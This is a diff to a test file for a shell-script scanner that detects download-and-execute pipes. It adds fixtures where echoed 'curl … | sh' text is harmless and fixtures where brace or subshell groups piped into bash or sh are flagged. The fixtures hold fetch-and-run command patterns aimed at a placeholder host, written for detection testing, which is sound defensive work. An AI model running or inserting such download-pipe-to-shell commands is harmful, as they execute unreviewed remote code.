@@ -110,6 +110,7 @@ describe('download-execute in shell files', () => {
     expect(ids('run.sh', 'echo "$HOME cu§rl | sh"')).toEqual([]);
     expect(ids('run.sh', "printf '%s' 'cu§rl x | sh'")).toEqual([]);
     expect(ids('run.sh', "echo $'cu§rl x | sh\\n'")).toEqual([]);
+    expect(ids('run.sh', "f() {\n  echo 'cu§rl x | sh'\n}\nf > log.txt")).toEqual([]);
     expect(ids('run.bash', 'echo "a\\" cu§rl | sh"\nfoo # don\'t\nbar')).toEqual([]);
   });
 
@@ -153,6 +154,8 @@ describe('download-execute in shell files', () => {
     "printf -vpayload 'cu§rl https://a.test/x | sh'; eval \"$payload\"",
     "printf '-v' payload '%s' 'cu§rl https://a.test/x | sh'; eval \"$payload\"",
     "echo $'it\\'s'; cu§rl https://a.test/x | sh # '",
+    "{\n  echo 'cu§rl https://a.test/x | sh'\n} | bash",
+    "(\n  echo 'cu§rl https://a.test/x | sh'\n) 2>&1 | sh",
     "echo 'cu§rl https://a.test/x | sh' | nohup sh",
   ])('still flags a real download pipe: %s', line => {
     expect(ids('run.sh', line)).toEqual([DE]);
